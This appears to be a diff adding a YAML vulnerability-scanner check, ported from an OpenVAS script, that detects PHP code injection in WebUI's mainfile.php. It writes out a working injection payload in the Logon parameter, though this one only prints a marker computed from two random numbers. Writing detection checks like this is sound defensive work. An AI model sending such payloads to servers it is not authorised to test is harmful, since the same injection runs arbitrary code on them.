@@ -1,0 +1,89 @@
+# WebUI mainfile.php — PHP code injection through the Logon parameter
+#
+# WebUI (a PHP web front-end) builds a PHP statement from the Logon parameter of mainfile.php without escaping, so a
+# value that closes the string literal runs PHP code on the server for any client.
+#
+# Detection (benign real-exploitation proof, QoD 97): under /webui or the web root, index.php must carry ">WebUI".
+# The feed then sends mainfile.php with Logon=';echo 'NOCTIS'.(a*b);' where a and b are random numbers. The product
+# never appears in the request, so a server that reflects the query is not reported. No command is run on the host
+# and nothing is read or written. The payload carries URL escapes, so it is sent verbatim over tcp_connect.
+#
+# Source: OpenVAS/Greenbone NVT 2015/gb_webui_rce_vuln.nasl (GPL-2.0-only).
+# Improvement over the NASL: it timed three ping delays (3, 5 and 7 seconds); the computed marker needs a single
+# request, does not depend on the target OS, and cannot be confused with a slow server.
+uid: 3785b007-abc4-4b1d-97d5-96bba0c057b9
+name: "WebUI mainfile.php Logon parameter PHP code injection"
+description: |
+  The WebUI web front-end inserts the Logon parameter of mainfile.php into a PHP statement without escaping, so an
+  unauthenticated request can run PHP code on the server.
+
+  Under /webui and the web root, the test checks that index.php belongs to WebUI, then sends mainfile.php with a
+  Logon value that closes the string and prints "NOCTIS" followed by the product of two random numbers. The finding
+  is reported when that product comes back in the response. The product never appears in the request, so a server
+  that reflects the URL is not reported. No command is run on the host.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [webui, php, rce, code-injection, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2015/gb_webui_rce_vuln.nasl (GPL-2.0-only)
+  - "https://www.exploit-db.com/search?q=WebUI+mainfile.php"
+
+steps:
+  - id: init-home
+    action: set_var
+    var_name: home
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["/webui", ""]
+      var: adir
+
+  - id: init-resp
+    action: set_var
+    var_name: resp
+    var_value: {connected: false, banner: ""}
+
+  - id: home
+    action: http_request
+    method: GET
+    path: "{{adir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: home
+
+  - id: expr
+    action: script
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ path: "/mainfile.php?username=RCE&password=RCE&_login=1&Logon=%27;echo%20%27NOCTIS%27.(" + a + "*" + b + ");%27", product: "NOCTIS" + (a * b) }
+    store_as: ex
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{adir}}{{ex.path}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "home.status == 200 && type_of(home.body) == \"string\" && home.body.contains(\">WebUI\")"
+    timeout_secs: 10
+    store_as: resp
+
+  - id: report
+    action: match
+    source: resp.banner
+    pattern: "NOCTIS[0-9]+"
+    condition: "resp.connected && type_of(resp.banner) == \"string\" && stridx(resp.banner, ex.product) >= 0"
+    on_match:
+      finding:
+        title: "WebUI mainfile.php Logon PHP code injection"
+        description: "mainfile.php evaluated PHP code carried by the Logon parameter: a request that printed a product of two random numbers got the product back, so any client can run PHP code on the server."
+        remediation: "Remove WebUI or upgrade to a version that escapes the Logon value; do not expose the application to untrusted networks."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "{{adir}}/mainfile.php with a Logon PHP expression returned {{ex.product}}"
+      stop: true
